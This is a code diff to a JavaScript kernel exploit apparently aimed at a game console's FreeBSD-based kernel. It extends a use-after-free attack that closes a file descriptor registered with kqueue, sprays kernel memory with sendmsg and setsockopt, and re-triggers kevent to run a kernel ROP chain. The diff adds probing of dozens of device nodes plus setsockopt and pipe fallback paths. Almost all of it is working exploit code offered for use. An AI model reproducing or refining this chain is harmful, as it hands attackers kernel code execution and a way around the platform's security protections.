@@ -1235,55 +1235,204 @@ function afterglow_make_karw() {
   arw.view(impl.wk_MOV_QWORD_PTR_RDI_RSI_RET).getBInt(0, true);
   arw.view(impl.wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX).getBInt(0, true);
 
-  logger.info('afterglow: opening /dev/apm...');
-  var kq_fd = fn.kqueue.invoke();
-  if (kq_fd === -1) throw new SyscallError('kqueue');
-  logger.debug('kq_fd: ' + kq_fd);
+  // --- Device probe: find a device with kqfilter support ---
+  var PROBE_DEVICES = [
+    '/dev/dipsw', '/dev/dipsw_dev',
+    '/dev/notification0', '/dev/notification1', '/dev/notification',
+    '/dev/crypto', '/dev/dce', '/dev/hdmi',
+    '/dev/gc', '/dev/ajm', '/dev/av_control',
+    '/dev/icc_power', '/dev/icc_configuration', '/dev/icc_thermal',
+    '/dev/icc_indicator', '/dev/icc_fan', '/dev/icc_device_power',
+    '/dev/uart_icc', '/dev/sbl_srv', '/dev/hmd_cmd', '/dev/hmd_snsr',
+    '/dev/camera', '/dev/syscon', '/dev/acpi', '/dev/pfskey',
+    '/dev/srtc', '/dev/bluetooth', '/dev/notification_server',
+    '/dev/dmem0', '/dev/dmem1', '/dev/dmem2',
+    '/dev/nvhost-ctrl', '/dev/console',
+    '/dev/rng', '/dev/random', '/dev/urandom', '/dev/null', '/dev/zero',
+    '/dev/devact', '/dev/gbase', '/dev/dbggc',
+    '/dev/npdrm', '/dev/authmgr', '/dev/vtrm',
+    '/dev/idata', '/dev/dngl', '/dev/diag',
+    '/dev/uvd', '/dev/vce', '/dev/scanin', '/dev/spk',
+    '/dev/hid', '/dev/s3da', '/dev/bluetooth_hid',
+    '/dev/apm'
+  ];
 
-  var root_fd = fn.open.invoke('/dev/apm', 2);
-  if (root_fd === -1) {
-    logger.error('open /dev/apm O_RDWR failed, errno=' + errno() + ': ' + strerror());
-    root_fd = fn.open.invoke('/dev/apm', 0);
-    if (root_fd === -1) {
-      throw new SyscallError('Cannot open /dev/apm (tried O_RDWR and O_RDONLY)');
+  function kqfilter_test(devpath) {
+    var fd = fn.open.invoke(devpath, 0);
+    if (fd < 0) fd = fn.open.invoke(devpath, 2);
+    if (fd < 0) return null;
+    var tq = fn.kqueue.invoke();
+    if (tq < 0) { fn.close.invoke(fd); return null; }
+    var tevt = kevent_struct.new();
+    tevt.ident = fd;
+    tevt.filter = EVFILT_READ;
+    tevt.flags = EV_ADD;
+    var rv = fn.kevent.invoke(tq, tevt.addr, 1, 0, 0, 0);
+    fn.close.invoke(tq);
+    fn.close.invoke(fd);
+    mem.free(tevt.addr);
+    return rv === 0;
+  }
+
+  logger.info('afterglow: probing devices for kqfilter support...');
+  var openable = [];
+  var kqdevices = [];
+  for (var pi = 0; pi < PROBE_DEVICES.length; pi++) {
+    var ppath = PROBE_DEVICES[pi];
+    var pfd = fn.open.invoke(ppath, 0);
+    if (pfd < 0) pfd = fn.open.invoke(ppath, 2);
+    if (pfd >= 0) {
+      openable.push(ppath);
+      fn.close.invoke(pfd);
+      if (kqfilter_test(ppath)) {
+        kqdevices.push(ppath);
+        logger.info('  ' + ppath + ' OPEN+KQFILTER');
+      } else {
+        logger.debug('  ' + ppath + ' open ok, no kqfilter');
+      }
     }
   }
-  logger.debug('root_fd: ' + root_fd);
+  logger.info('openable: ' + openable.join(', '));
+  logger.info('kqfilter: ' + (kqdevices.length ? kqdevices.join(', ') : '(none)'));
 
-  var clone_fd = fn.open.invoke('/dev/apm0', 2);
-  if (clone_fd === -1) {
-    clone_fd = fn.open.invoke('/dev/apm0', 0);
-    if (clone_fd === -1) throw new SyscallError('Cannot open /dev/apm0');
+  // --- Try device-based UAF on each kqfilter device ---
+  var krop_ok = false;
+  var kq_fd, evt, n;
+
+  for (var di = 0; di < kqdevices.length && !krop_ok; di++) {
+    var devpath = kqdevices[di];
+    logger.info('afterglow: trying UAF via ' + devpath + '...');
+
+    kq_fd = fn.kqueue.invoke();
+    if (kq_fd === -1) { logger.error('kqueue failed'); continue; }
+
+    var dev_fd = fn.open.invoke(devpath, 0);
+    if (dev_fd < 0) dev_fd = fn.open.invoke(devpath, 2);
+    if (dev_fd < 0) { fn.close.invoke(kq_fd); logger.error('open ' + devpath + ' failed'); continue; }
+
+    evt = kevent_struct.new();
+    evt.ident = dev_fd;
+    evt.filter = EVFILT_READ;
+    evt.flags = EV_ADD;
+
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n !== 0) {
+      logger.error('kevent register on ' + devpath + ' failed rv=' + n);
+      fn.close.invoke(dev_fd); fn.close.invoke(kq_fd);
+      mem.free(evt.addr);
+      continue;
+    }
+    logger.debug('kevent registered on ' + devpath);
+
+    fn.close.invoke(dev_fd);
+    logger.debug('closed ' + devpath + ' (UAF trigger)');
+
+    for (var si = 0; si < 0x100; si++) fn.sendmsg.invoke(0, msg.addr, 0);
+    logger.debug('sendmsg spray done');
+
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n === -1) {
+      krop_ok = true;
+      logger.info('afterglow: KROP executed via ' + devpath + ' !!');
+    } else {
+      logger.warn('KROP miss on ' + devpath + ' (kevent rv=' + n + '), trying next...');
+      fn.close.invoke(kq_fd);
+    }
+    mem.free(evt.addr);
   }
-  logger.debug('clone_fd: ' + clone_fd);
 
-  var clone_fd_alias = fn.open.invoke('/dev/apm0', 2);
-  if (clone_fd_alias === -1) {
-    clone_fd_alias = fn.open.invoke('/dev/apm0', 0);
-    if (clone_fd_alias === -1) throw new SyscallError('Cannot open /dev/apm0 alias');
+  // --- Setsockopt spray fallback (afterglow-g style) ---
+  if (!krop_ok && kqdevices.length > 0) {
+    logger.info('afterglow: retrying with setsockopt spray...');
+    var spray_socks = [];
+    for (var ssi = 0; ssi < 128; ssi++) {
+      var sfd = fn.socket.invoke(2, 2, 0);
+      if (sfd >= 0) spray_socks.push(sfd);
+    }
+    logger.debug('spray sockets: ' + spray_socks.length);
+
+    for (var di2 = 0; di2 < kqdevices.length && !krop_ok; di2++) {
+      var devpath2 = kqdevices[di2];
+      logger.info('afterglow: setsockopt UAF via ' + devpath2 + '...');
+
+      kq_fd = fn.kqueue.invoke();
+      if (kq_fd === -1) continue;
+
+      var dev_fd2 = fn.open.invoke(devpath2, 0);
+      if (dev_fd2 < 0) dev_fd2 = fn.open.invoke(devpath2, 2);
+      if (dev_fd2 < 0) { fn.close.invoke(kq_fd); continue; }
+
+      evt = kevent_struct.new();
+      evt.ident = dev_fd2;
+      evt.filter = EVFILT_READ;
+      evt.flags = EV_ADD;
+
+      n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+      if (n !== 0) { fn.close.invoke(dev_fd2); fn.close.invoke(kq_fd); mem.free(evt.addr); continue; }
+
+      fn.close.invoke(dev_fd2);
+
+      for (var sk = 0; sk < spray_socks.length; sk++) {
+        fn.setsockopt.invoke(spray_socks[sk], 17, 128, msg_iov.addr, NUM_IOV * iovec.sizeof);
+      }
+      logger.debug('setsockopt spray done');
+
+      n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+      if (n === -1) {
+        krop_ok = true;
+        logger.info('afterglow: KROP executed via setsockopt + ' + devpath2 + ' !!');
+      } else {
+        logger.warn('setsockopt KROP miss on ' + devpath2 + ' (rv=' + n + ')');
+        fn.close.invoke(kq_fd);
+      }
+      mem.free(evt.addr);
+    }
+    for (var sc2 = 0; sc2 < spray_socks.length; sc2++) fn.close.invoke(spray_socks[sc2]);
   }
-  logger.debug('clone_fd_alias: ' + clone_fd_alias);
 
-  var evt = kevent_struct.new();
-  evt.ident = clone_fd;
-  evt.filter = EVFILT_READ;
-  evt.flags = EV_ADD;
+  // --- Pipe fallback ---
+  if (!krop_ok) {
+    logger.info('afterglow: pipe fallback (no device UAF worked)...');
+    var pipe_buf = mem.alloc(8);
+    var prv = fn.pipe.invoke(pipe_buf);
+    if (prv !== 0) throw new SyscallError('pipe() for fallback');
+    var pipe_r = arw.view(pipe_buf).getInt32(0, true);
+    var pipe_w = arw.view(pipe_buf).getInt32(4, true);
+    var dup_fd = fn.dup.invoke(pipe_r);
+    if (dup_fd < 0) throw new SyscallError('dup for pipe fallback');
+    logger.debug('pipe fallback: r=' + pipe_r + ' w=' + pipe_w + ' dup=' + dup_fd);
 
-  logger.info('afterglow: registering kevent...');
-  var n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
-  if (n === -1) throw new SyscallError('kevent register');
-  logger.debug('kevent registered: ' + n);
+    kq_fd = fn.kqueue.invoke();
+    if (kq_fd === -1) throw new SyscallError('kqueue for pipe fallback');
 
-  logger.info('afterglow: triggering UAF...');
-  fn.close.invoke(clone_fd_alias);
+    evt = kevent_struct.new();
+    evt.ident = dup_fd;
+    evt.filter = EVFILT_READ;
+    evt.flags = EV_ADD;
 
-  logger.info('afterglow: spraying...');
-  for (var i = 0; i < 0x100; i++) fn.sendmsg.invoke(0, msg.addr, 0);
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n !== 0) throw new SyscallError('kevent register pipe fallback');
 
-  logger.info('afterglow: triggering KROP...');
-  n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
-  if (n !== -1) throw new Error('KROP failed !!');
-  logger.info('afterglow: KROP executed !!');
+    fn.close.invoke(dup_fd);
+
+    for (var fi = 0; fi < 0x200; fi++) fn.sendmsg.invoke(0, msg.addr, 0);
+    logger.debug('pipe fallback spray done (0x200)');
+
+    n = fn.kevent.invoke(kq_fd, evt.addr, 1, 0, 0, 0);
+    if (n === -1) {
+      krop_ok = true;
+      logger.info('afterglow: KROP executed via pipe fallback !!');
+    }
+    mem.free(evt.addr);
+    fn.close.invoke(pipe_r);
+    fn.close.invoke(pipe_w);
+  }
+
+  if (!krop_ok) {
+    throw new Error('FATAL: All UAF paths failed. Devices with kqfilter: ' +
+      (kqdevices.length ? kqdevices.join(', ') : 'none') +
+      '. Openable: ' + openable.join(', '));
+  }
 
   var kq_val = frame.get_value('kq');
   fdt_ofiles = frame.get_value('fdt_ofiles');
@@ -1421,6 +1570,7 @@ async function main() {
     fn.jitshm_create = new NativeFunction(0x215, 'number');
     fn.kexec = new NativeFunction(0x295, 'number');
     fn.sendmsg = new NativeFunction(0x1c, 'bint');
+    fn.dup = new NativeFunction(0x29, 'number');
     fn.kqueue = new NativeFunction(0x16a, 'number');
     fn.kevent = new NativeFunction(0x16b, 'number');
     logger.info('All syscall wrappers ready');
